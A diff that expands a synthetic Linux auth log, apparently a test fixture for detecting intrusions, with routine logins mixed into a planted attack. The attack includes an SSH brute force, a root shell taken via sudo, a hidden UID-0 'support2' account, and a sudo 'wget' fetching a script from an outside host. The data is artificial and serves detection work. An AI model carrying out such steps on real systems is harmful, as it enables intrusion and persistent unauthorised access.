@@ -1,6 +1,97 @@
-Jun 18 09:01:12 web01 sshd[4410]: Accepted password for alice from 192.168.1.20 port 53122 ssh2
-Jun 18 09:02:33 web01 sshd[4412]: Failed password for bob from 203.0.113.7 port 51044 ssh2
-Jun 18 09:02:35 web01 sshd[4412]: Failed password for invalid user admin from 203.0.113.7 port 51046 ssh2
-Jun 18 09:02:37 web01 sshd[4412]: Failed password for invalid user root from 203.0.113.7 port 51048 ssh2
-Jun 18 09:03:01 web01 sudo[4500]: pam_unix(sudo:auth): authentication failure; logname=alice uid=1000 user=alice
-Jun 18 09:05:10 web01 sshd[4530]: Accepted publickey for carol from 10.0.0.15 port 60022 ssh2
+Jun 18 06:05:40 db02 sshd[7600]: Accepted publickey for dbadmin from 10.0.0.9 port 58900 ssh2
+Jun 18 06:30:12 web01 sshd[4310]: Accepted password for alice from 192.168.1.20 port 52600 ssh2
+Jun 18 07:02:44 web02 sshd[2110]: Accepted publickey for bob from 10.0.0.21 port 59900 ssh2
+Jun 18 07:45:18 app01 sshd[3010]: Accepted password for carol from 192.168.1.33 port 51000 ssh2
+Jun 18 08:01:11 web01 sshd[4410]: Accepted password for alice from 192.168.1.20 port 53122 ssh2
+Jun 18 08:06:45 web02 sshd[2210]: Accepted publickey for bob from 10.0.0.21 port 60012 ssh2
+Jun 18 08:19:30 app01 sshd[3120]: Accepted password for carol from 192.168.1.33 port 51140 ssh2
+Jun 18 08:32:14 web01 sshd[4480]: Accepted password for dave from 192.168.1.41 port 52001 ssh2
+Jun 18 08:47:59 web02 systemd-logind[900]: New session 21 of user bob
+Jun 18 09:03:22 app01 sshd[3180]: Accepted publickey for deploy from 10.0.0.51 port 60220 ssh2
+Jun 18 09:15:40 web01 sudo[4600]: alice : TTY=pts/1 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/apt update
+Jun 18 09:28:05 web01 sshd[4655]: Accepted password for alice from 192.168.1.20 port 53180 ssh2
+Jun 18 09:41:18 db02 sshd[7720]: Accepted publickey for dbadmin from 10.0.0.9 port 59022 ssh2
+Jun 18 10:05:33 web02 sshd[2300]: Accepted password for bob from 10.0.0.21 port 60110 ssh2
+Jun 18 10:22:47 app01 sshd[3260]: Accepted password for carol from 192.168.1.33 port 51220 ssh2
+Jun 18 10:39:12 web01 CRON[5010]: pam_unix(cron:session): session opened for user root by (uid=0)
+Jun 18 11:11:55 web01 sshd[4720]: Accepted password for dave from 192.168.1.41 port 52090 ssh2
+Jun 18 11:34:08 db02 sudo[7800]: dbadmin : TTY=pts/0 ; PWD=/var/lib/postgres ; USER=root ; COMMAND=/usr/bin/systemctl restart postgresql
+Jun 18 11:52:13 app01 sshd[3300]: Accepted password for carol from 192.168.1.33 port 51300 ssh2
+Jun 18 13:02:40 web02 sshd[2410]: Accepted publickey for bob from 10.0.0.21 port 60230 ssh2
+Jun 18 13:25:19 app01 sshd[3340]: Accepted password for deploy from 10.0.0.51 port 60330 ssh2
+Jun 18 13:48:51 web01 sshd[4810]: Accepted password for alice from 192.168.1.20 port 53260 ssh2
+Jun 18 14:15:03 web01 systemd-logind[900]: New session 44 of user alice
+Jun 18 14:33:27 db02 sshd[7900]: Accepted publickey for dbadmin from 10.0.0.9 port 59120 ssh2
+Jun 18 15:09:44 web02 sshd[2510]: Accepted password for carol from 192.168.1.33 port 51410 ssh2
+Jun 18 15:41:22 app01 sshd[3420]: Accepted publickey for deploy from 10.0.0.51 port 60440 ssh2
+Jun 18 15:58:47 web01 sshd[4960]: Accepted password for alice from 192.168.1.20 port 53350 ssh2
+Jun 18 16:12:08 web01 sshd[4910]: Accepted password for dave from 192.168.1.41 port 52210 ssh2
+Jun 18 16:35:55 web01 sudo[5100]: dave : TTY=pts/2 ; PWD=/home/dave ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog
+Jun 18 16:58:30 db02 sshd[7990]: Accepted publickey for dbadmin from 10.0.0.9 port 59210 ssh2
+Jun 18 17:20:14 web02 sshd[2610]: Accepted password for bob from 10.0.0.21 port 60510 ssh2
+Jun 18 17:44:39 app01 sshd[3510]: Accepted password for carol from 192.168.1.33 port 51520 ssh2
+Jun 18 02:10:02 web01 sshd[8801]: Failed password for invalid user admin from 203.0.113.45 port 40001 ssh2
+Jun 18 02:10:04 web01 sshd[8802]: Failed password for invalid user root from 203.0.113.45 port 40005 ssh2
+Jun 18 02:10:07 web01 sshd[8803]: Failed password for invalid user test from 203.0.113.45 port 40009 ssh2
+Jun 18 02:10:09 web01 sshd[8804]: Failed password for invalid user oracle from 203.0.113.45 port 40013 ssh2
+Jun 18 02:10:12 web01 sshd[8805]: Failed password for invalid user postgres from 203.0.113.45 port 40017 ssh2
+Jun 18 02:10:15 web01 sshd[8806]: Failed password for invalid user ubuntu from 203.0.113.45 port 40021 ssh2
+Jun 18 02:10:18 web01 sshd[8807]: Failed password for invalid user guest from 203.0.113.45 port 40025 ssh2
+Jun 18 02:10:21 web01 sshd[8808]: Failed password for invalid user user from 203.0.113.45 port 40029 ssh2
+Jun 18 02:10:24 web01 sshd[8809]: Failed password for invalid user admin from 203.0.113.45 port 40033 ssh2
+Jun 18 02:10:27 web01 sshd[8810]: Failed password for root from 203.0.113.45 port 40037 ssh2
+Jun 18 02:10:30 web01 sshd[8811]: Failed password for invalid user deploy from 203.0.113.45 port 40041 ssh2
+Jun 18 02:10:33 web01 sshd[8812]: Failed password for invalid user jenkins from 203.0.113.45 port 40045 ssh2
+Jun 18 02:10:36 web01 sshd[8813]: Failed password for invalid user git from 203.0.113.45 port 40049 ssh2
+Jun 18 02:10:39 web01 sshd[8814]: Failed password for invalid user mysql from 203.0.113.45 port 40053 ssh2
+Jun 18 02:10:42 web01 sshd[8815]: Failed password for invalid user ftp from 203.0.113.45 port 40057 ssh2
+Jun 18 02:10:45 web01 sshd[8816]: Failed password for invalid user admin from 203.0.113.45 port 40061 ssh2
+Jun 18 02:10:48 web01 sshd[8817]: Failed password for invalid user administrator from 203.0.113.45 port 40065 ssh2
+Jun 18 02:10:51 web01 sshd[8818]: Failed password for invalid user support from 203.0.113.45 port 40069 ssh2
+Jun 18 02:10:54 web01 sshd[8819]: Failed password for invalid user info from 203.0.113.45 port 40073 ssh2
+Jun 18 02:10:57 web01 sshd[8820]: Failed password for root from 203.0.113.45 port 40077 ssh2
+Jun 18 02:11:00 web01 sshd[8821]: Failed password for invalid user oracle from 203.0.113.45 port 40081 ssh2
+Jun 18 02:11:03 web01 sshd[8822]: Failed password for invalid user pi from 203.0.113.45 port 40085 ssh2
+Jun 18 02:11:06 web01 sshd[8823]: Failed password for invalid user tomcat from 203.0.113.45 port 40089 ssh2
+Jun 18 02:11:09 web01 sshd[8824]: Failed password for invalid user webmaster from 203.0.113.45 port 40093 ssh2
+Jun 18 02:11:12 web01 sshd[8825]: Failed password for invalid user admin from 203.0.113.45 port 40097 ssh2
+Jun 18 02:11:15 web01 sshd[8826]: Failed password for admin from 203.0.113.45 port 40101 ssh2
+Jun 18 02:11:18 web01 sshd[8827]: Failed password for admin from 203.0.113.45 port 40105 ssh2
+Jun 18 02:11:21 web01 sshd[8828]: Failed password for admin from 203.0.113.45 port 40109 ssh2
+Jun 18 02:11:25 web01 sshd[8829]: Accepted password for admin from 203.0.113.45 port 40113 ssh2
+Jun 18 02:11:30 web01 sudo[8830]: pam_unix(sudo:auth): authentication failure; logname= uid=0 user=root
+Jun 18 02:11:48 web01 sshd[8831]: Accepted password for admin from 203.0.113.45 port 40140 ssh2
+Jun 18 03:01:05 web02 sshd[9001]: Accepted password for svc_backup from 198.51.100.23 port 44510 ssh2
+Jun 18 03:01:40 web02 sudo[9010]: pam_unix(sudo:auth): authentication failure; logname=svc_backup uid=1002 user=root
+Jun 18 03:01:55 web02 sudo[9011]: pam_unix(sudo:auth): authentication failure; logname=svc_backup uid=1002 user=root
+Jun 18 03:02:11 web02 sudo[9012]: pam_unix(sudo:auth): authentication failure; logname=svc_backup uid=1002 user=root
+Jun 18 03:02:33 web02 sudo[9013]: svc_backup : TTY=pts/3 ; PWD=/tmp ; USER=root ; COMMAND=/bin/bash
+Jun 18 03:03:10 web02 useradd[9020]: new user: name=support2, UID=0, GID=0, home=/home/support2, shell=/bin/bash
+Jun 18 03:03:12 web02 passwd[9021]: password for user support2 changed by root
+Jun 18 03:03:50 web02 sshd[9030]: Accepted password for support2 from 198.51.100.23 port 44590 ssh2
+Jun 18 03:04:25 web02 sudo[9035]: support2 : TTY=pts/4 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/wget http://192.0.2.88/x.sh
+Jun 18 03:05:01 web02 sshd[9040]: Failed password for invalid user oracle from 198.51.100.23 port 44620 ssh2
+Jun 18 03:05:44 web02 sudo[9045]: pam_unix(sudo:auth): authentication failure; logname=svc_backup uid=1002 user=root
+Jun 18 04:17:09 app01 sshd[9100]: Accepted password for alice from 203.0.113.45 port 41200 ssh2
+Jun 18 04:18:33 app01 sshd[9101]: User alice not allowed because account is locked
+Jun 18 04:19:02 app01 sshd[9102]: Failed password for invalid user disabled_user from 203.0.113.45 port 41230 ssh2
+Jun 18 04:55:21 app01 sshd[9110]: Accepted password for support2 from 198.51.100.23 port 41320 ssh2
+Jun 18 05:03:48 db02 sshd[9200]: Failed password for invalid user admin from 198.51.100.77 port 42010 ssh2
+Jun 18 05:04:15 db02 sshd[9201]: Failed password for invalid user admin from 198.51.100.77 port 42014 ssh2
+Jun 18 06:50:33 web01 sshd[4350]: Accepted password for alice from 192.168.1.20 port 52640 ssh2
+Jun 18 07:25:50 app01 sshd[3060]: Accepted publickey for deploy from 10.0.0.51 port 60050 ssh2
+Jun 18 12:08:31 web01 sshd[4760]: Accepted password for dave from 192.168.1.41 port 52150 ssh2
+Jun 18 12:33:57 db02 sshd[7850]: Accepted publickey for dbadmin from 10.0.0.9 port 59160 ssh2
+Jun 18 12:51:40 web02 sudo[2460]: bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+Jun 18 18:14:22 web01 sshd[5210]: Accepted password for alice from 192.168.1.20 port 53600 ssh2
+Jun 18 18:39:05 app01 sshd[3610]: Accepted publickey for deploy from 10.0.0.51 port 60600 ssh2
+Jun 18 19:01:48 web02 sshd[2710]: Accepted password for bob from 10.0.0.21 port 60710 ssh2
+Jun 18 19:27:33 db02 sshd[8010]: Accepted publickey for dbadmin from 10.0.0.9 port 59310 ssh2
+Jun 18 20:05:19 web01 sshd[5310]: Accepted password for dave from 192.168.1.41 port 52410 ssh2
+Jun 18 20:33:44 app01 sshd[3710]: Accepted password for carol from 192.168.1.33 port 51720 ssh2
+Jun 18 21:12:07 web02 systemd-logind[900]: New session 88 of user bob
+Jun 18 21:48:50 web01 CRON[5510]: pam_unix(cron:session): session opened for user root by (uid=0)
+Jun 18 22:15:31 db02 sshd[8110]: Accepted publickey for dbadmin from 10.0.0.9 port 59410 ssh2
+Jun 18 22:47:12 web01 sshd[5410]: Accepted password for alice from 192.168.1.20 port 53710 ssh2
+Jun 18 23:09:55 app01 sshd[3810]: Accepted password for deploy from 10.0.0.51 port 60810 ssh2
+Jun 18 23:38:20 web02 sshd[2810]: Accepted password for bob from 10.0.0.21 port 60910 ssh2
